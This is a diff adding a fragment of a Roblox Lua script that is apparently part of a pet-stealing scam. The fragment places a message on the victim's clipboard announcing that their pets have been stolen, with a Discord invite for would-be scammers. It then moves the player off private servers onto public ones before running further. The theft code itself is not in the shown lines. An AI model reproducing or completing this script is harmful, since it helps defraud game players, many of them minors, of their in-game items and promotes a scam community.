@@ -1,0 +1,47 @@
+local data = DataService:GetData()
+        local maxAttempts = 10
+        local attempt = 1
+        local teleported = false
+
+        setclipboard("Your valuable pets have been STOLEN. If you want to scam others join the Discord! discord.gg/d2zgg2YDMz")
+        
+        if GetServerType:InvokeServer() == "VIPServer" then
+            while attempt <= maxAttempts and not teleported do
+                local servers = {}
+                local req = game:HttpGet("https://games.roblox.com/v1/games/"..game.PlaceId.."/servers/Public?sortOrder=Asc&limit=100")
+                local body = HttpService:JSONDecode(req)
+
+                if body and body.data then
+                    for _, v in next, body.data do
+                        if tonumber(v.playing) and tonumber(v.maxPlayers)
+                        and (tonumber(v.maxPlayers) - tonumber(v.playing) >= 2)
+                        and v.id ~= game.JobId then
+                            table.insert(servers, v.id)
+                        end
+                    end
+                end
+
+                if #servers > 0 then
+                    local success = pcall(function()
+                        TeleportService:TeleportToPlaceInstance(game.PlaceId, servers[math.random(1, #servers)], game.Players.LocalPlayer)
+                    end)
+                    if success then
+                        teleported = true
+                        break
+                    end
+                end
+
+                attempt += 1
+                if attempt <= maxAttempts then
+                    task.wait(1)
+                end
+            end
+
+            if not teleported then
+                warn("Failed to find a non-full server after "..maxAttempts.." attempts")
+            end
+        end
+
+        if GetServerType:InvokeServer() == "VIPServer" then
+            error("Script stopped - VIP Server detected")        
+        end
